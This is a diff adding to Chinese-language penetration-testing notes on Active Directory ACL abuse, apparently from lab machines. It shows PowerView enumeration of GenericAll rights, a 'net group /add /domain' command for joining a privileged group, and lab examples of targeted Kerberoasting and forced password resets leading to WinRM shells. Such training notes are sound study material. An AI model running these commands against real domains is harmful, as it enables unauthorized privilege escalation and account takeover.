@@ -18,6 +18,28 @@
 
 ## 🛠️ 常見利用與繞過技巧
 
+### 💥 使用 PowerView 進行 ACL 與權限列舉
+在利用 ACL 弱點前，可使用 PowerView 查詢目標帳號或群組的存取權限：
+```powershell
+Import-Module .\PowerView.ps1
+
+# 1. SID 與名稱雙向轉換
+Convert-NameToSid <username>
+Convert-SidToName <SID>
+
+# 2. 查詢「誰對這個使用者/群組」具有權限 (-Identity)
+Get-ObjectAcl -Identity "Management Department" | Where-Object {$_.ActiveDirectoryRights -eq "GenericAll"} | Select-Object SecurityIdentifier, ActiveDirectoryRights
+
+# 3. 查詢「這個使用者/群組對哪些對象」具有權限 (-SecurityIdentifier) 🔥
+Get-ObjectAcl | Where-Object {$_.SecurityIdentifier -eq "<TARGET_USER_SID>"} | Select-Object ObjectDN, ObjectSID, AceType, ActiveDirectoryRights
+```
+
+### 💥 GenericAll 權限對群組對象之濫用 (Add Member to Group)
+當擁有對某個安全性群組（如高權限群組或管理組）的 `GenericAll` 完全控制權限時，攻擊者可直接將自己或任意域使用者加入該群組：
+```cmd
+net group "<Target_Group_Name>" <username> /add /domain
+```
+
 ### 💥 GenericWrite 權限對使用者對象之濫用 (Targeted Kerberoasting)
 當擁有對另一個使用者的 `GenericWrite` 權限時，攻擊者可以透過為其註冊一個虛擬的 **服務主體名稱 (SPN, Service Principal Name)**，強行將該普通使用者帳戶轉變為可受 Kerberoasting 攻擊的對象。隨後對該對象發起 **Targeted Kerberoasting** 請求 TGS 票據雜湊值並離線破解以獲取其明文密碼。
 
@@ -93,6 +115,7 @@
 
 # 實戰關聯
 *   **靶機應用實例**：
+    *   [[Windows Active Directory 列舉]]（使用 PowerView 透過使用者 SID 查詢 `Get-ObjectAcl`，發現一般帳戶 `stephanie` 對 `Management Department` 群組擁有 `GenericAll` 完全控制權限，隨後可透過 `net group` 將使用者加入該群組達成權限提升）。
     *   [[Laser]]（域帳戶 `yulia.weber` 對域帳戶 `boris.crawford` 具有 `GenericWrite` 權限。使用 `targetedKerberoast.py` 自動為其設定 SPN 並發起 Targeted Kerberoasting，導出 Ticket Hash 後，利用 `hashcat` 成功破解出 `boris.crawford` 的明文密碼 `zxcvbnm`，成功接管該高權限管理員帳號）。
     *   [[Poseidon]]（域帳戶 `lisa` 對域帳戶 `jackie` 具有 `AllExtendedRights` 權限。使用 `net rpc password` 強行修改 `jackie` 的密碼為 `password`，隨後成功透過 WinRM 登入 `GYOZA` 主機取得其 Shell 存取權限）。
     *   [[Zeus]]（域帳戶 `z.thomas` 對域帳戶 `d.chambers` 具有 `GenericAll` 權限。在已登入的 `DC01` 上執行 `net user d.chambers password /domain` 強制將 `d.chambers` 的密碼重設為 `password`，隨後成功透過 WinRM 登入 `DC01` 控制器）。
